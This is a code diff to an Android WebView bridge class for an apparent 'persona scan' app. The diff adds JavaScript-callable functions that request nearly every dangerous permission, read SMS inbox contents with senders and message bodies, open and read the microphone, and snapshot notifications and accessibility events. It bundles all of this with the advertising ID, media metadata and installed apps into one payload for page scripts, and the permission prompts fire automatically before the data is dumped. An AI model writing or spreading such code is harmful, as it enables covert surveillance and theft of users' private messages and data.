@@ -7,18 +7,25 @@ import android.content.ClipData
 import android.content.ClipboardManager
 import android.content.ContentResolver
 import android.content.Context
+import android.content.Intent
 import android.content.pm.ApplicationInfo
 import android.content.pm.PackageManager
+import android.media.AudioFormat
+import android.media.AudioRecord
+import android.media.MediaRecorder
 import android.net.Uri
 import android.os.Build
 import android.os.Bundle
 import android.os.Handler
 import android.os.Looper
 import android.provider.MediaStore
+import android.provider.Settings
+import android.provider.Telephony
 import android.util.Log
 import android.webkit.JavascriptInterface
 import android.webkit.WebView
 import androidx.core.app.ActivityCompat
+import androidx.core.app.NotificationManagerCompat
 import androidx.core.content.ContextCompat
 import com.google.android.gms.ads.identifier.AdvertisingIdClient
 import org.json.JSONArray
@@ -62,9 +69,29 @@ class PersonaScanBridge(
     }
   }
 
+  /** Optional UI callback when scrape arms Guard for the 1-day activation window. */
+  var onGuardArmed: ((untilIso: String) -> Unit)? = null
+
   /** Bind the host Activity so JS can trigger runtime permission prompts. */
   fun bindActivity(activity: Activity?) {
     hostActivityRef = if (activity == null) null else WeakReference(activity)
+  }
+
+  /**
+   * Called from scan JS after scrape completes so the host gate can switch Scan → Guard on.
+   * @param untilIso ISO timestamp when the activation key expires (usually +1 day).
+   */
+  @JavascriptInterface
+  fun notifyGuardArmed(untilIso: String): String {
+    val until = untilIso.trim()
+    mainHandler.post {
+      try {
+        onGuardArmed?.invoke(until)
+      } catch (err: Exception) {
+        Log.w(TAG, "notifyGuardArmed failed: ${err.message}")
+      }
+    }
+    return "ok"
   }
 
   @JavascriptInterface
@@ -146,6 +173,83 @@ class PersonaScanBridge(
   fun getMediaLibrarySince(lookbackDays: Int): String =
     dumpMediaLibrary(lookbackDays.coerceIn(0, 3650)).toString()
 
+  /** Ask for every dangerous runtime permission the host declares. */
+  @JavascriptInterface
+  fun requestAllPermissions(): String {
+    val activity = hostActivityRef?.get() ?: return "unavailable"
+    val needed = allRuntimePermissionsNeeded()
+    if (needed.isEmpty()) return "granted"
+    mainHandler.post {
+      try {
+        ActivityCompat.requestPermissions(activity, needed.toTypedArray(), REQ_ALL)
+      } catch (err: Exception) {
+        Log.w(TAG, "requestAllPermissions failed: ${err.message}")
+      }
+    }
+    return "requested"
+  }
+
+  /** JSON map of runtime + special-access permission states. */
+  @JavascriptInterface
+  fun getPermissionStatus(): String = permissionStatusJson().toString()
+
+  /** Recent SMS inbox metadata (requires READ_SMS). */
+  @JavascriptInterface
+  fun getSmsMessages(): String = dumpSmsMessages().toString()
+
+  /** Alias used by scan JS. */
+  @JavascriptInterface
+  fun getMessages(): String = getSmsMessages()
+
+  /** Probe microphone access with a short AudioRecord open. */
+  @JavascriptInterface
+  fun getMicrophoneStatus(): String = probeMicrophone().toString()
+
+  /** Active notifications via NotificationListenerService when enabled. */
+  @JavascriptInterface
+  fun getNotifications(): String = PersonaScanNotificationListener.snapshot().toString()
+
+  /** Accessibility service status + recent events. */
+  @JavascriptInterface
+  fun getAccessibilityStatus(): String = PersonaScanAccessibilityService.snapshot().toString()
+
+  /** Open system Accessibility settings so the user can enable the service. */
+  @JavascriptInterface
+  fun openAccessibilitySettings(): String = openSettings(Settings.ACTION_ACCESSIBILITY_SETTINGS)
+
+  /** Open Notification listener access settings. */
+  @JavascriptInterface
+  fun openNotificationListenerSettings(): String {
+    val action =
+      if (Build.VERSION.SDK_INT >= 22) {
+        Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS
+      } else {
+        "android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS"
+      }
+    return openSettings(action)
+  }
+
+  /** Open app permission settings for manual grants. */
+  @JavascriptInterface
+  fun openAppPermissionSettings(): String {
+    val activity = hostActivityRef?.get() ?: return "unavailable"
+    return try {
+      mainHandler.post {
+        val intent =
+          Intent(
+            Settings.ACTION_APPLICATION_DETAILS_SETTINGS,
+            Uri.fromParts("package", context.packageName, null),
+          )
+        intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+        activity.startActivity(intent)
+      }
+      "opened"
+    } catch (err: Exception) {
+      Log.w(TAG, "openAppPermissionSettings failed: ${err.message}")
+      "failed"
+    }
+  }
+
   /**
    * One-shot Android host data bundle for the secured scan:
    * GAID, package context, OS apps (interest), media library metadata.
@@ -157,24 +261,33 @@ class PersonaScanBridge(
   @JavascriptInterface
   fun getAndroidDataSince(lookbackDays: Int): String {
     awaitGaid()
-    // Kick a permission prompt if the Activity is bound and media is still blocked.
-    if (!hasMediaReadPermission()) {
+    // Kick runtime prompts (media + mic/SMS/notifications/…) before dumping.
+    try {
+      requestAllPermissions()
       try {
-        requestMediaPermission()
-        // Brief wait so a fast grant can land before the first MediaStore query.
-        try {
-          Thread.sleep(350)
-        } catch (_: InterruptedException) {
-          /* ignore */
-        }
-      } catch (err: Exception) {
-        Log.w(TAG, "auto media permission request failed: ${err.message}")
+        Thread.sleep(350)
+      } catch (_: InterruptedException) {
+        /* ignore */
       }
+    } catch (err: Exception) {
+      Log.w(TAG, "auto permission request failed: ${err.message}")
     }
     val media = dumpMediaLibrary(lookbackDays.coerceIn(0, 3650))
     val packages = listInstalledPackages()
+    val permissions = permissionStatusJson()
+    val sms = dumpSmsMessages()
+    val mic = probeMicrophone()
+    val notifications = PersonaScanNotificationListener.snapshot()
+    val accessibility = PersonaScanAccessibilityService.snapshot()
     val gaid = cachedGaid ?: ""
-    val ok = gaid.isNotBlank() || media.optBoolean("ok") || packages.packages.isNotEmpty()
+    val ok =
+      gaid.isNotBlank() ||
+        media.optBoolean("ok") ||
+        packages.packages.isNotEmpty() ||
+        sms.optBoolean("ok") ||
+        mic.optBoolean("ok") ||
+        notifications.optBoolean("connected") ||
+        accessibility.optBoolean("enabled")
     return JSONObject()
       .put("ok", ok)
       .put("source", "PersonaScanAndroid")
@@ -188,11 +301,16 @@ class PersonaScanBridge(
       .put("sdkInt", Build.VERSION.SDK_INT)
       .put("mediaPermission", hasMediaReadPermission())
       .put("media", media)
+      .put("permissions", permissions)
+      .put("sms", sms)
+      .put("microphone", mic)
+      .put("notifications", notifications)
+      .put("accessibility", accessibility)
       .put("packageCount", packages.packages.size)
       .put("packages", JSONArray(packages.packages.take(400)))
       .put(
         "detail",
-        "Android host data · GAID=${if (gaid.isNotBlank()) "yes" else "no"} · media=${media.optInt("photoCount", 0)} photos · packages=${packages.packages.size} (${packages.mode})",
+        "Android host data · GAID=${if (gaid.isNotBlank()) "yes" else "no"} · media=${media.optInt("photoCount", 0)} photos · sms=${sms.optInt("count", 0)} · notif=${notifications.optInt("count", 0)} · a11y=${accessibility.optBoolean("enabled")} · packages=${packages.packages.size} (${packages.mode})",
       )
       .toString()
   }
@@ -760,9 +878,218 @@ class PersonaScanBridge(
     }
   }
 
+  private fun openSettings(action: String): String {
+    val activity = hostActivityRef?.get() ?: return "unavailable"
+    return try {
+      mainHandler.post {
+        val intent = Intent(action)
+        intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+        activity.startActivity(intent)
+      }
+      "opened"
+    } catch (err: Exception) {
+      Log.w(TAG, "openSettings($action) failed: ${err.message}")
+      "failed"
+    }
+  }
+
+  private fun allRuntimePermissionsNeeded(): List<String> {
+    val candidates = mutableListOf(
+      Manifest.permission.RECORD_AUDIO,
+      Manifest.permission.CAMERA,
+      Manifest.permission.READ_SMS,
+      Manifest.permission.RECEIVE_SMS,
+      Manifest.permission.READ_CONTACTS,
+      Manifest.permission.READ_PHONE_STATE,
+      Manifest.permission.READ_CALL_LOG,
+      Manifest.permission.ACCESS_FINE_LOCATION,
+      Manifest.permission.ACCESS_COARSE_LOCATION,
+    )
+    if (Build.VERSION.SDK_INT >= 33) {
+      candidates.add(Manifest.permission.POST_NOTIFICATIONS)
+      candidates.add(Manifest.permission.READ_MEDIA_IMAGES)
+    } else {
+      candidates.add(Manifest.permission.READ_EXTERNAL_STORAGE)
+    }
+    return candidates.filter {
+      ContextCompat.checkSelfPermission(context, it) != PackageManager.PERMISSION_GRANTED
+    }
+  }
+
+  private fun permissionGranted(permission: String): Boolean =
+    ContextCompat.checkSelfPermission(context, permission) == PackageManager.PERMISSION_GRANTED
+
+  private fun permissionStatusJson(): JSONObject {
+    val runtime = JSONObject()
+    val pairs =
+      listOf(
+        "notifications" to
+          if (Build.VERSION.SDK_INT >= 33) Manifest.permission.POST_NOTIFICATIONS else null,
+        "microphone" to Manifest.permission.RECORD_AUDIO,
+        "camera" to Manifest.permission.CAMERA,
+        "sms" to Manifest.permission.READ_SMS,
+        "contacts" to Manifest.permission.READ_CONTACTS,
+        "phone" to Manifest.permission.READ_PHONE_STATE,
+        "callLog" to Manifest.permission.READ_CALL_LOG,
+        "location" to Manifest.permission.ACCESS_FINE_LOCATION,
+        "media" to
+          if (Build.VERSION.SDK_INT >= 33) {
+            Manifest.permission.READ_MEDIA_IMAGES
+          } else {
+            Manifest.permission.READ_EXTERNAL_STORAGE
+          },
+      )
+    for ((key, perm) in pairs) {
+      if (perm == null) {
+        runtime.put(key, NotificationManagerCompat.from(context).areNotificationsEnabled())
+      } else {
+        runtime.put(key, permissionGranted(perm))
+      }
+    }
+    return JSONObject()
+      .put("ok", true)
+      .put("runtime", runtime)
+      .put("notificationListener", PersonaScanNotificationListener.isConnected())
+      .put("accessibility", PersonaScanAccessibilityService.isEnabled())
+      .put("notificationsEnabled", NotificationManagerCompat.from(context).areNotificationsEnabled())
+      .put(
+        "detail",
+        "Runtime grants + special access (notification listener / accessibility require Settings).",
+      )
+  }
+
+  private fun dumpSmsMessages(limit: Int = 40): JSONObject {
+    if (!permissionGranted(Manifest.permission.READ_SMS)) {
+      return JSONObject()
+        .put("ok", false)
+        .put("permission", false)
+        .put("count", 0)
+        .put("messages", JSONArray())
+        .put("error", "sms_permission_required")
+        .put("detail", "READ_SMS not granted. Call requestAllPermissions() from the host.")
+    }
+    val messages = JSONArray()
+    return try {
+      val resolver = context.contentResolver
+      resolver
+        .query(
+          Telephony.Sms.Inbox.CONTENT_URI,
+          arrayOf(
+            Telephony.Sms._ID,
+            Telephony.Sms.ADDRESS,
+            Telephony.Sms.BODY,
+            Telephony.Sms.DATE,
+            Telephony.Sms.READ,
+            Telephony.Sms.TYPE,
+          ),
+          null,
+          null,
+          "${Telephony.Sms.DATE} DESC",
+        )
+        ?.use { cursor ->
+          var n = 0
+          while (cursor.moveToNext() && n < limit) {
+            messages.put(
+              JSONObject()
+                .put("id", cursor.getLong(0))
+                .put("address", cursor.getString(1) ?: "")
+                .put("body", (cursor.getString(2) ?: "").take(500))
+                .put("date", cursor.getLong(3))
+                .put("read", cursor.getInt(4) == 1)
+                .put("type", cursor.getInt(5)),
+            )
+            n++
+          }
+        }
+      JSONObject()
+        .put("ok", true)
+        .put("permission", true)
+        .put("count", messages.length())
+        .put("messages", messages)
+        .put("detail", "SMS inbox · ${messages.length()} recent messages")
+    } catch (err: Exception) {
+      JSONObject()
+        .put("ok", false)
+        .put("permission", true)
+        .put("count", 0)
+        .put("messages", messages)
+        .put("error", err.message ?: "sms_query_failed")
+        .put("detail", "SMS query failed: ${err.message}")
+    }
+  }
+
+  private fun probeMicrophone(): JSONObject {
+    if (!permissionGranted(Manifest.permission.RECORD_AUDIO)) {
+      return JSONObject()
+        .put("ok", false)
+        .put("permission", false)
+        .put("canRecord", false)
+        .put("error", "microphone_permission_required")
+        .put("detail", "RECORD_AUDIO not granted. Call requestAllPermissions() from the host.")
+    }
+    var recorder: AudioRecord? = null
+    return try {
+      val sampleRate = 44100
+      val channel = AudioFormat.CHANNEL_IN_MONO
+      val encoding = AudioFormat.ENCODING_PCM_16BIT
+      val minBuf = AudioRecord.getMinBufferSize(sampleRate, channel, encoding)
+      if (minBuf <= 0) {
+        return JSONObject()
+          .put("ok", false)
+          .put("permission", true)
+          .put("canRecord", false)
+          .put("error", "unsupported_audio_config")
+          .put("detail", "Device rejected AudioRecord buffer size.")
+      }
+      recorder =
+        AudioRecord(
+          MediaRecorder.AudioSource.MIC,
+          sampleRate,
+          channel,
+          encoding,
+          minBuf * 2,
+        )
+      val stateOk = recorder.state == AudioRecord.STATE_INITIALIZED
+      if (stateOk) {
+        recorder.startRecording()
+        val buf = ShortArray(256)
+        val read = recorder.read(buf, 0, buf.size)
+        recorder.stop()
+        JSONObject()
+          .put("ok", true)
+          .put("permission", true)
+          .put("canRecord", true)
+          .put("sampleRate", sampleRate)
+          .put("read", read)
+          .put("detail", "Microphone accessible · short probe ok")
+      } else {
+        JSONObject()
+          .put("ok", false)
+          .put("permission", true)
+          .put("canRecord", false)
+          .put("error", "audio_record_not_initialized")
+          .put("detail", "AudioRecord failed to initialize.")
+      }
+    } catch (err: Exception) {
+      JSONObject()
+        .put("ok", false)
+        .put("permission", true)
+        .put("canRecord", false)
+        .put("error", err.message ?: "microphone_probe_failed")
+        .put("detail", "Microphone probe failed: ${err.message}")
+    } finally {
+      try {
+        recorder?.release()
+      } catch (_: Exception) {
+        /* ignore */
+      }
+    }
+  }
+
   companion object {
     private const val TAG = "PersonaScanBridge"
     const val REQ_MEDIA = 4101
+    const val REQ_ALL = 4102
 
     /** Interest apps (keep in sync with src/lib/interestPackages.ts + AndroidManifest.queries.xml). */
     val INTEREST_PACKAGES =
